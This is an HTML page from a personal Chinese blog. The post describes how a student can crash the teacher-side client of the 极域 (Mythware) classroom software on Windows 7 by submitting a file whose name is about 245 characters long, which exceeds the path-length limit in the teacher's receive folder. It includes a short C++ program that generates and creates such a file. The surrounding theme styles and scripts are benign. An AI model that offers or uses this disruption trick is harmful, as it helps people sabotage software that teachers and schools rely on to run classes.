@@ -1,0 +1,707 @@
+<!DOCTYPE html>
+<html lang="zh-CN" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>极域课堂 windows文件名长度漏洞 - zcygod 的博客</title>
+<script>
+(function(){
+  try {
+    var t = localStorage.getItem('blog-theme');
+    document.documentElement.setAttribute('data-theme', t === 'light' ? 'light' : 'dark');
+  } catch (e) { document.documentElement.setAttribute('data-theme', 'dark'); }
+})();
+</script>
+<link rel="stylesheet" href="../assets/vendor/normalize/normalize.min.css">
+<link rel="stylesheet" href="../assets/vendor/animate/animate.min.css">
+<link rel="stylesheet" href="../assets/vendor/fontawesome/css/all.min.css">
+<style>
+  :root, [data-theme="dark"] {
+    color-scheme: dark;
+    --bg-fallback: linear-gradient(135deg, #0b1020 0%, #131a2e 48%, #1a1030 100%);
+    --page-overlay: linear-gradient(160deg, rgba(8, 11, 20, .80), rgba(12, 16, 30, .62) 48%, rgba(18, 10, 30, .80));
+    --bg-filter: blur(10px) saturate(1.15) brightness(.68);
+    --glass-bg: rgba(20, 24, 38, .52);
+    --glass-bg-strong: rgba(20, 24, 38, .68);
+    --glass-border: rgba(255, 255, 255, .13);
+    --glass-border-hover: rgba(171, 199, 255, .48);
+    --glass-hover: rgba(255, 255, 255, .09);
+    --glass-shadow: 0 18px 50px rgba(0, 0, 0, .45), 0 2px 8px rgba(0, 0, 0, .3);
+    --fg: #eef1f8;
+    --fg-variant: rgba(238, 241, 248, .84);
+    --muted: rgba(238, 241, 248, .64);
+    --faint: rgba(238, 241, 248, .44);
+    --border: rgba(255, 255, 255, .13);
+    --accent: #9cc0ff;
+    --accent-2: #c4a7ff;
+    --accent-fg: #05214d;
+    --accent-soft: rgba(156, 192, 255, .14);
+    --accent-strong: rgba(156, 192, 255, .24);
+    --accent-line: #7db4ff;
+    --code-bg: rgba(8, 11, 20, .55);
+    --inline-code-bg: rgba(255, 255, 255, .10);
+    --divider: rgba(255, 255, 255, .11);
+    --avatar-ring: rgba(255, 255, 255, .72);
+    --shadow-soft: 0 10px 30px rgba(0, 0, 0, .35);
+  }
+  [data-theme="light"] {
+    color-scheme: light;
+    --bg-fallback: linear-gradient(135deg, #e9efff 0%, #f8f9fd 48%, #f2ecff 100%);
+    --page-overlay: linear-gradient(160deg, rgba(252, 253, 255, .84), rgba(244, 247, 253, .68) 48%, rgba(252, 247, 255, .84));
+    --bg-filter: blur(10px) saturate(1.08) brightness(1.02);
+    --glass-bg: rgba(255, 255, 255, .58);
+    --glass-bg-strong: rgba(255, 255, 255, .76);
+    --glass-border: rgba(255, 255, 255, .85);
+    --glass-border-hover: rgba(37, 99, 235, .42);
+    --glass-hover: rgba(37, 99, 235, .08);
+    --glass-shadow: 0 18px 44px rgba(30, 41, 90, .16), 0 2px 8px rgba(30, 41, 90, .06);
+    --fg: #1c2030;
+    --fg-variant: #353b4d;
+    --muted: rgba(28, 32, 48, .64);
+    --faint: rgba(28, 32, 48, .44);
+    --border: rgba(28, 32, 48, .12);
+    --accent: #2563eb;
+    --accent-2: #7c3aed;
+    --accent-fg: #ffffff;
+    --accent-soft: rgba(37, 99, 235, .10);
+    --accent-strong: rgba(37, 99, 235, .18);
+    --accent-line: #2563eb;
+    --code-bg: rgba(241, 244, 250, .85);
+    --inline-code-bg: rgba(28, 32, 48, .07);
+    --divider: rgba(28, 32, 48, .10);
+    --avatar-ring: rgba(255, 255, 255, .95);
+    --shadow-soft: 0 10px 28px rgba(30, 41, 90, .12);
+  }
+  * { box-sizing: border-box; }
+  [hidden] { display: none !important; }
+  html { -webkit-text-size-adjust: 100%; scroll-behavior: smooth; }
+  body {
+    margin: 0;
+    min-height: 100vh;
+    background: var(--bg-fallback);
+    color: var(--fg);
+    font-family: "HarmonyOS Sans SC", "PingFang SC", "Microsoft YaHei", system-ui, -apple-system, "Segoe UI", sans-serif;
+    font-size: 15.5px;
+    line-height: 1.78;
+    -webkit-font-smoothing: antialiased;
+    transition: color .2s ease;
+    overflow-x: hidden;
+  }
+  ::selection { background: var(--accent-strong); }
+  a { color: var(--accent); text-decoration: none; }
+  button { font-family: inherit; }
+
+  /* Frosted full-screen backdrop layers */
+  .site-bg {
+    position: fixed; inset: -24px; z-index: -3;
+    background: var(--bg-fallback);
+    background-size: cover;
+    background-position: center;
+    filter: var(--bg-filter);
+    transform: scale(1.04);
+    transition: filter .25s ease;
+  }
+  .site-bg.has-image { background-image: var(--bg-image); }
+  .site-overlay {
+    position: fixed; inset: 0; z-index: -2;
+    background: var(--page-overlay);
+    pointer-events: none;
+  }
+
+  /* Glass utility */
+  .glass {
+    background: var(--glass-bg);
+    border: 1px solid var(--glass-border);
+    -webkit-backdrop-filter: blur(18px) saturate(1.35);
+    backdrop-filter: blur(18px) saturate(1.35);
+    box-shadow: var(--glass-shadow);
+    border-radius: 20px;
+  }
+
+  /* Floating glass navbar */
+  .navbar {
+    position: sticky; top: 0; z-index: 40;
+    display: flex; justify-content: center;
+    padding: 16px 16px 0;
+    pointer-events: none;
+  }
+  .navbar__inner {
+    pointer-events: auto;
+    display: flex; align-items: center; gap: 10px;
+    width: min(100%, 1120px); min-height: 54px; max-width: 100%; padding: 7px 10px 7px 8px;
+    border-radius: 999px;
+    background: var(--glass-bg-strong);
+    border: 1px solid var(--glass-border);
+    -webkit-backdrop-filter: blur(20px) saturate(1.4);
+    backdrop-filter: blur(20px) saturate(1.4);
+    box-shadow: var(--glass-shadow);
+  }
+  .navbar__brand {
+    display: inline-flex; align-items: center; gap: 9px;
+    color: var(--fg); text-decoration: none; white-space: nowrap;
+    padding-right: 4px;
+  }
+  .navbar__avatar {
+    width: 38px; height: 38px; border-radius: 50%; object-fit: cover; flex: none;
+    border: 2px solid var(--avatar-ring);
+    box-shadow: 0 0 0 3px var(--accent-soft);
+    background: var(--glass-hover);
+  }
+  .navbar__name {
+    font-family: "Segoe Script", "Bradley Hand", "Lucida Handwriting", "Pacifico", cursive;
+    font-size: 20px; font-weight: 600; letter-spacing: .01em; line-height: 1;
+  }
+  .navbar__sep { width: 1px; height: 22px; background: var(--divider); flex: none; }
+  .navbar__links { display: flex; align-items: center; gap: 2px; }
+  .navbar__link {
+    display: inline-flex; align-items: center; gap: 6px;
+    height: 34px; padding: 0 12px; border-radius: 999px;
+    color: var(--muted); font-size: 13.5px; font-weight: 500;
+    text-decoration: none; white-space: nowrap;
+    transition: background .15s, color .15s;
+  }
+  .navbar__link i { font-size: 13px; }
+  .navbar__link:hover { background: var(--glass-hover); color: var(--fg); }
+  .navbar__stat {
+    display: inline-flex; align-items: center; gap: 7px;
+    height: 34px; padding: 0 13px; border-radius: 999px;
+    background: var(--glass-bg); border: 1px solid var(--glass-border);
+    color: var(--muted); font-size: 12.5px; white-space: nowrap;
+  }
+  .navbar__stat i { color: var(--accent); font-size: 12.5px; }
+  .navbar__stat strong { color: var(--fg-variant); font-weight: 600; }
+  .navbar__stat-dot { opacity: .45; }
+  .navbar__spacer { flex: 1 1 auto; min-width: 4px; }
+  .theme-btn {
+    display: inline-flex; align-items: center; justify-content: center;
+    width: 36px; height: 36px; flex: none; padding: 0;
+    border: 1px solid transparent; border-radius: 50%;
+    background: transparent; color: var(--fg-variant); font-size: 15px; cursor: pointer;
+    transition: background .15s, color .15s, border-color .15s;
+  }
+  .theme-btn:hover { background: var(--glass-hover); color: var(--fg); border-color: var(--glass-border); }
+  .theme-btn:focus-visible, .navbar__brand:focus-visible, .navbar__link:focus-visible {
+    outline: 2px solid var(--accent); outline-offset: 2px;
+  }
+  @media (max-width: 560px) {
+    .navbar { padding: 10px 10px 0; }
+    .navbar__inner { height: 48px; min-height: 48px; padding: 5px 8px 5px 6px; gap: 6px; }
+    .navbar__avatar { width: 32px; height: 32px; }
+    .navbar__name { font-size: 17px; }
+    .navbar__link { padding: 0 9px; font-size: 13px; }
+    .navbar__stat { display: none; }
+  }
+
+  .navbar__inner { width: min(100%, 1180px); }
+  .navbar__current {
+    display: inline-flex; align-items: center; gap: 6px; min-width: 0;
+    font-size: 13px; color: var(--muted); white-space: nowrap; overflow: hidden;
+  }
+  .navbar__current i { color: var(--accent); font-size: 13px; flex: none; }
+  .navbar__current .label { flex: none; }
+  .navbar__current .txt { color: var(--fg); font-weight: 600; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+
+  .read-progress {
+    position: fixed; top: 0; left: 0; height: 3px; width: 0; z-index: 70;
+    background: linear-gradient(90deg, var(--accent), var(--accent-2));
+    box-shadow: 0 0 10px var(--accent-soft);
+    transition: width .08s linear;
+  }
+
+  .article-layout { max-width: 900px; margin: 0 auto; padding: 26px 20px 72px; }
+  .article-layout.has-toc {
+    max-width: 1180px;
+    display: grid; grid-template-columns: minmax(0, 1fr) 240px;
+    gap: 20px; align-items: start;
+  }
+  .article-card {
+    padding: 34px 38px 38px;
+    background: var(--glass-bg-strong);
+    min-width: 0;
+  }
+  .article-body h2[id], .article-body h3[id] { scroll-margin-top: 96px; }
+
+  /* Table of contents */
+  .toc {
+    position: sticky; top: 86px;
+    padding: 14px 12px; border-radius: 18px;
+    max-height: calc(100vh - 110px); overflow-y: auto;
+    background: var(--glass-bg-strong);
+    scrollbar-width: thin;
+  }
+  .toc__head {
+    display: flex; align-items: center; gap: 7px;
+    margin: 0 4px 8px; font-size: 13px; font-weight: 650; color: var(--fg);
+  }
+  .toc__head i { color: var(--accent); font-size: 13px; }
+  .toc__list { display: flex; flex-direction: column; gap: 1px; }
+  .toc__link {
+    display: block; padding: 5px 9px;
+    border-left: 2px solid transparent; border-radius: 0 8px 8px 0;
+    color: var(--muted); font-size: 12.5px; line-height: 1.5;
+    text-decoration: none; overflow-wrap: anywhere;
+    transition: color .15s, background .15s, border-color .15s;
+  }
+  .toc__link--h3 { padding-left: 20px; font-size: 12px; }
+  .toc__link:hover { color: var(--fg); background: var(--glass-hover); }
+  .toc__link.active {
+    color: var(--accent); border-left-color: var(--accent);
+    background: var(--accent-soft); font-weight: 600;
+  }
+  .toc-fab { display: none; }
+
+  /* Prev / Next article navigation */
+  .post-nav {
+    display: grid; grid-template-columns: 1fr 1fr; gap: 12px;
+    margin-top: 26px; padding-top: 18px; border-top: 1px solid var(--divider);
+  }
+  .post-nav__item {
+    display: flex; flex-direction: column; gap: 4px; min-width: 0;
+    padding: 12px 14px; border-radius: 14px;
+    background: var(--glass-bg); border: 1px solid var(--glass-border);
+    color: inherit; text-decoration: none;
+    transition: border-color .15s, transform .15s, background .15s;
+  }
+  .post-nav__item:hover { border-color: var(--glass-border-hover); background: var(--glass-hover); transform: translateY(-2px); }
+  .post-nav__item--next { text-align: right; }
+  .post-nav__label {
+    display: inline-flex; align-items: center; gap: 5px;
+    font-size: 12px; color: var(--accent); font-weight: 600;
+  }
+  .post-nav__item--next .post-nav__label { justify-content: flex-end; }
+  .post-nav__title { font-size: 14px; font-weight: 600; color: var(--fg); overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+  .post-nav__date { font-size: 12px; color: var(--muted); }
+  .post-nav__item--home {
+    flex-direction: row; align-items: center; justify-content: space-between;
+    gap: 12px; text-align: left;
+    background: linear-gradient(135deg, var(--accent-soft), transparent 70%), var(--glass-bg);
+    border-color: var(--glass-border-hover);
+  }
+  .post-nav__item--home:hover {
+    background: linear-gradient(135deg, var(--accent-strong), transparent 70%), var(--glass-hover);
+  }
+  .post-nav__item--single { grid-column: 1 / -1; width: 100%; max-width: 440px; margin: 0 auto; }
+  .post-nav__home-main { display: flex; align-items: center; gap: 11px; min-width: 0; }
+  .post-nav__home-icon {
+    flex: none; width: 38px; height: 38px; border-radius: 50%;
+    display: inline-flex; align-items: center; justify-content: center;
+    background: var(--accent-soft); color: var(--accent); font-size: 15px;
+    border: 1px solid var(--glass-border-hover);
+  }
+  .post-nav__home-text { display: flex; flex-direction: column; gap: 2px; min-width: 0; }
+  .post-nav__home-title { font-size: 14px; font-weight: 650; color: var(--fg); }
+  .post-nav__home-sub { font-size: 12px; color: var(--muted); white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+  .post-nav__home-arrow { flex: none; color: var(--accent); font-size: 13px; transition: transform .18s ease; }
+  .post-nav__item--home:hover .post-nav__home-arrow { transform: translateX(4px); }
+
+  /* Back to top */
+  .back-top {
+    position: fixed; right: 22px; bottom: 24px; z-index: 55;
+    width: 42px; height: 42px; padding: 0; border-radius: 50%;
+    border: 1px solid var(--glass-border); background: var(--glass-bg-strong);
+    -webkit-backdrop-filter: blur(14px); backdrop-filter: blur(14px);
+    color: var(--fg); box-shadow: var(--glass-shadow); cursor: pointer;
+    display: inline-flex; align-items: center; justify-content: center; font-size: 15px;
+    opacity: 0; visibility: hidden; transform: translateY(8px);
+    transition: opacity .2s, transform .2s, visibility .2s, border-color .15s, color .15s;
+  }
+  .back-top.show { opacity: 1; visibility: visible; transform: none; }
+  .back-top:hover { border-color: var(--glass-border-hover); color: var(--accent); }
+  .doc-head { margin-bottom: 26px; padding-bottom: 20px; border-bottom: 1px solid var(--divider); }
+  h1.title { font-size: 31px; line-height: 1.32; font-weight: 700; margin: 0 0 12px; letter-spacing: -.01em; color: var(--fg); }
+  .meta { display: flex; align-items: center; gap: 16px; color: var(--muted); font-size: 13.5px; margin: 0; flex-wrap: wrap; }
+  .meta-item { display: inline-flex; align-items: center; gap: 6px; }
+  .meta-item i { font-size: 13px; opacity: .9; }
+
+  .article-body { font-size: 15.5px; line-height: 1.85; color: var(--fg-variant); word-break: break-word; }
+  .article-body > :first-child { margin-top: 0; }
+  .article-body h1, .article-body h2, .article-body h3, .article-body h4 {
+    color: var(--fg); line-height: 1.4; margin: 1.75em 0 .65em; font-weight: 650;
+  }
+  .article-body h1 { font-size: 25px; }
+  .article-body h2 { font-size: 21px; padding-bottom: 7px; border-bottom: 1px solid var(--divider); }
+  .article-body h3 { font-size: 18px; }
+  .article-body p, .article-body ul, .article-body ol, .article-body blockquote, .article-body pre, .article-body table { margin: 0 0 1.15em; }
+  .article-body ul, .article-body ol { padding-left: 1.5em; }
+  .article-body li + li { margin-top: .3em; }
+  .article-body a { color: var(--accent); text-decoration: none; border-bottom: 1px dashed var(--accent-line); }
+  .article-body a:hover { border-bottom-style: solid; }
+  .article-body blockquote {
+    margin-left: 0; padding: 10px 16px; border-left: 3px solid var(--accent);
+    background: var(--glass-bg); border-radius: 0 12px 12px 0; color: var(--fg-variant);
+  }
+  .article-body blockquote > :last-child { margin-bottom: 0; }
+  .article-body code {
+    font-family: "JetBrains Mono", ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: .88em; padding: 2px 6px; border-radius: 6px;
+    background: var(--inline-code-bg); border: 1px solid var(--divider);
+  }
+  .article-body pre {
+    padding: 14px 16px; border-radius: 12px; background: var(--code-bg);
+    border: 1px solid var(--divider); overflow-x: auto; line-height: 1.58;
+    -webkit-backdrop-filter: blur(8px); backdrop-filter: blur(8px);
+  }
+  .article-body pre code { padding: 0; border: 0; background: none; font-size: 13.5px; }
+  .article-body table { width: 100%; border-collapse: collapse; font-size: 14.5px; display: block; overflow-x: auto; }
+  .article-body th, .article-body td { padding: 8px 12px; border: 1px solid var(--divider); text-align: left; }
+  .article-body th { background: var(--glass-bg); font-weight: 600; color: var(--fg); }
+  .article-body img { max-width: 100%; border-radius: 12px; box-shadow: var(--shadow-soft); }
+  .article-body hr { border: 0; border-top: 1px solid var(--divider); margin: 2em 0; }
+  mjx-container { overflow-x: auto; overflow-y: hidden; max-width: 100%; }
+  mjx-container[display="true"] { display: block; margin: 1.1em 0 !important; text-align: center; }
+
+  /* Blue wavy underline annotations */
+  .ann {
+    text-decoration-line: underline;
+    text-decoration-style: wavy;
+    text-decoration-color: var(--accent-line);
+    text-decoration-thickness: 1.5px;
+    text-underline-offset: 4px;
+    cursor: pointer;
+    border-radius: 3px;
+    padding: 0 1px;
+    transition: background-color .15s ease;
+  }
+  .ann:hover, .ann.active { background: var(--accent-soft); }
+  .ann.active { background: var(--accent-strong); }
+
+  .annot-bar {
+    margin-top: 36px; padding-top: 16px; border-top: 1px solid var(--divider);
+    display: flex; align-items: center; justify-content: space-between; gap: 12px;
+    color: var(--muted); font-size: 13.5px; flex-wrap: wrap;
+  }
+  .annot-open-all {
+    display: inline-flex; align-items: center; gap: 6px;
+    height: 34px; padding: 0 14px; border-radius: 999px;
+    border: 1px solid var(--glass-border); background: var(--glass-bg); color: var(--fg);
+    font-size: 13px; cursor: pointer; transition: border-color .15s, color .15s, background .15s;
+  }
+  .annot-open-all:hover { border-color: var(--glass-border-hover); color: var(--accent); background: var(--glass-hover); }
+
+  /* Annotation detail modal */
+  .ann-backdrop {
+    position: fixed; inset: 0; z-index: 60;
+    background: rgba(6, 9, 18, .45);
+    -webkit-backdrop-filter: blur(6px); backdrop-filter: blur(6px);
+    display: flex; align-items: flex-end; justify-content: center;
+  }
+  .ann-sheet {
+    width: min(470px, 100vw); max-height: 82vh; overflow-y: auto;
+    background: var(--glass-bg-strong);
+    border: 1px solid var(--glass-border);
+    -webkit-backdrop-filter: blur(22px) saturate(1.4); backdrop-filter: blur(22px) saturate(1.4);
+    box-shadow: var(--glass-shadow);
+    border-radius: 22px 22px 0 0; padding: 18px 20px 24px;
+  }
+  @media (min-width: 760px) {
+    .ann-backdrop { align-items: center; }
+    .ann-sheet { border-radius: 20px; max-height: 76vh; }
+  }
+  .ann-sheet__head { display: flex; align-items: center; justify-content: space-between; margin-bottom: 12px; }
+  .ann-sheet__title { font-size: 15.5px; font-weight: 650; color: var(--fg); margin: 0; }
+  .ann-close {
+    width: 32px; height: 32px; border-radius: 50%; border: 1px solid var(--glass-border);
+    background: var(--glass-bg); color: var(--muted); cursor: pointer; font-size: 15px; line-height: 1;
+    display: inline-flex; align-items: center; justify-content: center;
+  }
+  .ann-close:hover { color: var(--fg); background: var(--glass-hover); }
+  .ann-quote {
+    margin: 0 0 12px; padding: 8px 12px; border-left: 3px solid var(--accent);
+    background: var(--glass-bg); border-radius: 0 10px 10px 0;
+    font-size: 13.5px; color: var(--fg-variant);
+  }
+  .ann-note-list { list-style: none; margin: 0; padding: 0; display: flex; flex-direction: column; gap: 10px; }
+  .ann-note-item {
+    padding: 10px 12px; border-radius: 12px; background: var(--glass-bg);
+    border: 1px solid var(--divider);
+    font-size: 14.5px; line-height: 1.68; color: var(--fg); white-space: pre-wrap; overflow-wrap: anywhere;
+  }
+  .ann-note-item__q {
+    font-size: 12.5px; color: var(--muted); border-left: 2px solid var(--accent);
+    padding-left: 8px; margin-bottom: 7px; cursor: pointer;
+  }
+  @media (max-width: 980px) {
+    .article-layout.has-toc { display: block; max-width: 900px; }
+    .toc {
+      display: none; position: fixed; left: 14px; right: 14px; bottom: 74px; top: auto;
+      z-index: 56; max-height: 56vh; padding: 14px 14px;
+    }
+    .toc.open { display: block; }
+    .toc-fab {
+      display: inline-flex; align-items: center; justify-content: center; gap: 6px;
+      position: fixed; left: 18px; bottom: 22px; z-index: 57;
+      height: 40px; padding: 0 14px; border-radius: 999px;
+      border: 1px solid var(--glass-border); background: var(--glass-bg-strong);
+      -webkit-backdrop-filter: blur(14px); backdrop-filter: blur(14px);
+      color: var(--fg); font-size: 13px; font-weight: 600; box-shadow: var(--glass-shadow); cursor: pointer;
+    }
+    .toc-fab i { color: var(--accent); }
+  }
+  @media (max-width: 640px) {
+    .article-layout { padding: 16px 12px 56px; }
+    .article-card { padding: 22px 18px 26px; border-radius: 18px; }
+    h1.title { font-size: 25px; }
+    .post-nav { grid-template-columns: 1fr; }
+    .navbar__current .label, .navbar__current i { display: none; }
+  }
+
+</style>
+<script>
+window.MathJax = {
+  tex: {
+    inlineMath: [['$', '$'], ['\\(', '\\)']],
+    displayMath: [['$$', '$$'], ['\\[', '\\]']],
+    processEscapes: true
+  },
+  svg: { fontCache: 'local' }
+};
+</script>
+<script defer src="../assets/vendor/mathjax/tex-svg.js"></script>
+</head>
+<body data-slug="极域课堂-windows文件名长度漏洞">
+<div class="read-progress" id="read-progress"></div>
+<div class="site-bg has-image" style="--bg-image: url('../assets/bg-1798723350.jpg')"></div><div class="site-overlay"></div>
+<header class="navbar article-nav">
+  <div class="navbar__inner">
+    <a class="navbar__brand" href="../index.html">
+      <img class="navbar__avatar" src="https://q1.qlogo.cn/g?b=qq&amp;nk=3208287369&amp;s=100" alt="Sleepy" onerror="this.style.display='none'">
+      <span class="navbar__name">Sleepy</span>
+    </a>
+    <span class="navbar__sep"></span><nav class="navbar__links" aria-label="导航"><a class="navbar__link" href="../index.html"><i class="fa-solid fa-arrow-left"></i><span>返回导航页</span></a><span class="navbar__sep"></span><span class="navbar__current" title="正在阅读：极域课堂 windows文件名长度漏洞"><i class="fa-solid fa-book-open-reader"></i><span class="label">正在阅读：</span><span class="txt">极域课堂 windows文件名长度漏洞</span></span></nav><span class="navbar__spacer"></span>
+    <button type="button" class="theme-btn" id="theme-toggle" title="切换主题" aria-label="切换主题">
+      <i id="theme-icon" class="fa-solid fa-sun"></i>
+    </button>
+  </div>
+</header>
+<main class="article-layout">
+  <article class="article-card glass animate__animated animate__fadeInUp">
+    <header class="doc-head">
+      <h1 class="title">极域课堂 windows文件名长度漏洞</h1>
+      <p class="meta">
+        <span class="meta-item">
+          <i class="fa-regular fa-calendar"></i>
+          <time datetime="2025-09-27">2025-09-27</time>
+        </span>
+        <span class="meta-item"><i class="fa-regular fa-clock"></i><span>约 1 分钟读完</span></span><span class="meta-item"><i class="fa-solid fa-font"></i><span>264 字</span></span>
+        
+      </p>
+    </header>
+    <div class="article-body" id="article-body">
+<h1>本思路适用windows7 系统因为好像windows10以后没有文件名限制了</h1>
+<hr>
+<ul>
+<li>先说思路：因为windows 7的默认最长文件名长度为260，而这个长度，是带目录的长度，比如你放在C:\1111.txt的文件名长度应该是11，而你放在(桌面)C:\Users\Administrator\Desktop\1111.txt的文件名长度肯定是大于11的，而我们正好可以利用这个漏洞</li>
+</ul>
+<blockquote>
+<p>如何利用这个漏洞？</p>
+</blockquote>
+<p>老师端极域的文件默认接受路径肯定不是根目录(除非老师颠了，给了极域管理员并且手动调成了一个盘根目录)，但是我们本地文件创建可以在根目录,所以我们可以在C盘根目录运行使用底下的程序来创建一个文件名长度为245左右的文件，并且提交到老师那里</p>
+<p>老师端的极域就会因为处理不了这么长的文件名而爆炸了</p>
+<p>2025年9月27日14:54:36 -zcygod</p>
+<hr>
+<pre><code class="language-cpp">#include&lt;bits/stdc++.h&gt;
+#include&lt;windows.h&gt;
+using namespace std;
+const int MAX_LENGTH=245;
+int main(){
+    string s=&quot;&quot;;
+    srand(time(0));
+    for(int i=1;i&lt;=MAX_LENGTH;i++){
+        s+=(rand()%10)+&#39;0&#39;;
+    }
+    s+=&quot;.txt&quot;;
+    string command=&quot;echo &gt;&quot;+s;
+    system(command.c_str());
+    return 0;
+}
+</code></pre>
+
+    </div>
+    
+    <nav class="post-nav" aria-label="文章导航"><a class="post-nav__item post-nav__item--prev" href="b2075题解.html"><span class="post-nav__label"><i class="fa-solid fa-arrow-left"></i>上一篇</span><span class="post-nav__title">B2075题解</span><span class="post-nav__date">2025-01-25</span></a><a class="post-nav__item post-nav__item--next" href="p12245-题解-并查集.html"><span class="post-nav__label">下一篇<i class="fa-solid fa-arrow-right"></i></span><span class="post-nav__title">P12245 题解 | 并查集</span><span class="post-nav__date">2025-10-14</span></a></nav>
+  </article>
+  
+</main>
+
+<button type="button" class="back-top" id="back-top" aria-label="回到顶部" title="回到顶部"><i class="fa-solid fa-arrow-up"></i></button>
+
+<div class="ann-backdrop" id="ann-modal" hidden>
+  <div class="ann-sheet" role="dialog" aria-modal="true" aria-labelledby="ann-modal-title">
+    <div class="ann-sheet__head">
+      <h2 class="ann-sheet__title" id="ann-modal-title">批注详情</h2>
+      <button type="button" class="ann-close" id="ann-close" aria-label="关闭"><i class="fa-solid fa-xmark"></i></button>
+    </div>
+    <div class="ann-quote" id="ann-quote" hidden></div>
+    <ul class="ann-note-list" id="ann-list"></ul>
+  </div>
+</div>
+
+<script id="ann-data" type="application/json">[]</script>
+<script>
+
+(function(){
+  var btn = document.getElementById('theme-toggle');
+  var icon = document.getElementById('theme-icon');
+  function sync() {
+    var cur = document.documentElement.getAttribute('data-theme') || 'dark';
+    if (icon) {
+      icon.className = cur === 'dark' ? 'fa-solid fa-sun' : 'fa-solid fa-moon';
+    }
+    if (btn) {
+      btn.setAttribute('title', cur === 'dark' ? '切换到浅色主题' : '切换到暗色主题');
+      btn.setAttribute('aria-label', cur === 'dark' ? '切换到浅色主题' : '切换到暗色主题');
+    }
+  }
+  sync();
+  if (btn) btn.addEventListener('click', function(){
+    var cur = document.documentElement.getAttribute('data-theme') || 'dark';
+    var next = cur === 'dark' ? 'light' : 'dark';
+    document.documentElement.setAttribute('data-theme', next);
+    try { localStorage.setItem('blog-theme', next); } catch (e) {}
+    sync();
+  });
+})();
+
+(function(){
+  var raw = document.getElementById('ann-data');
+  var list = [];
+  try { list = JSON.parse(raw ? raw.textContent : '[]'); } catch (e) {}
+  var byId = {};
+  list.forEach(function(a){ byId[a.id] = a; });
+
+  var modal = document.getElementById('ann-modal');
+  var titleEl = document.getElementById('ann-modal-title');
+  var quoteEl = document.getElementById('ann-quote');
+  var listEl = document.getElementById('ann-list');
+  var closeBtn = document.getElementById('ann-close');
+  var openAllBtn = document.getElementById('open-all-ann');
+
+  function clearActive(){
+    document.querySelectorAll('.ann.active').forEach(function(el){ el.classList.remove('active'); });
+  }
+  function closeModal(){
+    modal.hidden = true;
+    clearActive();
+  }
+  function openSingle(id){
+    var item = byId[id];
+    if (!item) return;
+    clearActive();
+    document.querySelectorAll('.ann[data-id="' + id + '"]').forEach(function(el){ el.classList.add('active'); });
+    titleEl.textContent = '批注详情';
+    quoteEl.hidden = false;
+    quoteEl.textContent = item.quote;
+    listEl.innerHTML = '';
+    (item.notes || []).forEach(function(n){
+      var li = document.createElement('li');
+      li.className = 'ann-note-item';
+      li.textContent = n;
+      listEl.appendChild(li);
+    });
+    modal.hidden = false;
+  }
+  function openAll(){
+    clearActive();
+    titleEl.textContent = '全部批注（' + list.length + '）';
+    quoteEl.hidden = true;
+    listEl.innerHTML = '';
+    list.forEach(function(item){
+      var li = document.createElement('li');
+      li.className = 'ann-note-item';
+      var q = document.createElement('div');
+      q.className = 'ann-note-item__q';
+      q.textContent = item.quote;
+      q.onclick = function(){
+        closeModal();
+        var sp = document.querySelector('.ann[data-id="' + item.id + '"]');
+        if (sp) { sp.scrollIntoView({behavior:'smooth', block:'center'}); sp.classList.add('active'); }
+      };
+      li.appendChild(q);
+      var body = document.createElement('div');
+      body.textContent = (item.notes || []).join('\n');
+      li.appendChild(body);
+      listEl.appendChild(li);
+    });
+    modal.hidden = false;
+  }
+
+  document.addEventListener('click', function(e){
+    var sp = e.target.closest && e.target.closest('.ann');
+    if (sp) { openSingle(sp.getAttribute('data-id')); return; }
+    if (e.target === modal) closeModal();
+  });
+  document.addEventListener('keydown', function(e){
+    if (e.key === 'Escape' && !modal.hidden) closeModal();
+    if ((e.key === 'Enter' || e.key === ' ') && e.target.classList && e.target.classList.contains('ann')) {
+      e.preventDefault();
+      openSingle(e.target.getAttribute('data-id'));
+    }
+  });
+  if (closeBtn) closeBtn.onclick = closeModal;
+  if (openAllBtn) openAllBtn.onclick = openAll;
+})();
+</script>
+<script>
+(function(){
+  var progress = document.getElementById('read-progress');
+  var backTop = document.getElementById('back-top');
+  var headings = Array.prototype.slice.call(document.querySelectorAll('.article-body h2[id], .article-body h3[id]'));
+  var tocLinks = Array.prototype.slice.call(document.querySelectorAll('.toc__link'));
+  var toc = document.getElementById('toc');
+  var tocFab = document.getElementById('toc-fab');
+
+  function onScroll(){
+    var doc = document.documentElement;
+    var max = doc.scrollHeight - window.innerHeight;
+    var pct = max > 0 ? Math.min(100, Math.max(0, (window.scrollY / max) * 100)) : 100;
+    if (progress) progress.style.width = pct + '%';
+    if (backTop) backTop.classList.toggle('show', window.scrollY > 320);
+    if (headings.length && tocLinks.length) {
+      var currentId = headings[0].id;
+      var atBottom = window.scrollY + window.innerHeight >= doc.scrollHeight - 4;
+      if (atBottom) {
+        currentId = headings[headings.length - 1].id;
+      } else {
+        var y = window.scrollY + 150;
+        for (var i = 0; i < headings.length; i++) {
+          var top = headings[i].getBoundingClientRect().top + window.scrollY;
+          if (top <= y) currentId = headings[i].id; else break;
+        }
+      }
+      tocLinks.forEach(function(a){
+        a.classList.toggle('active', a.getAttribute('data-target') === currentId);
+      });
+    }
+  }
+  window.addEventListener('scroll', onScroll, { passive: true });
+  window.addEventListener('resize', onScroll);
+  onScroll();
+
+  if (backTop) backTop.addEventListener('click', function(){
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+  });
+  if (tocFab && toc) {
+    tocFab.addEventListener('click', function(e){
+      e.stopPropagation();
+      toc.classList.toggle('open');
+    });
+    document.addEventListener('click', function(e){
+      if (toc.classList.contains('open') && !toc.contains(e.target) && !tocFab.contains(e.target)) {
+        toc.classList.remove('open');
+      }
+    });
+    toc.addEventListener('click', function(e){
+      if (e.target.closest && e.target.closest('.toc__link')) toc.classList.remove('open');
+    });
+  }
+
+  try {
+    var slug = document.body.getAttribute('data-slug') || '';
+    if (slug) {
+      localStorage.setItem('blog-last-read', JSON.stringify({ slug: slug, at: Date.now() }));
+    }
+  } catch (e) {}
+})();
+</script>
+</body>
+</html>
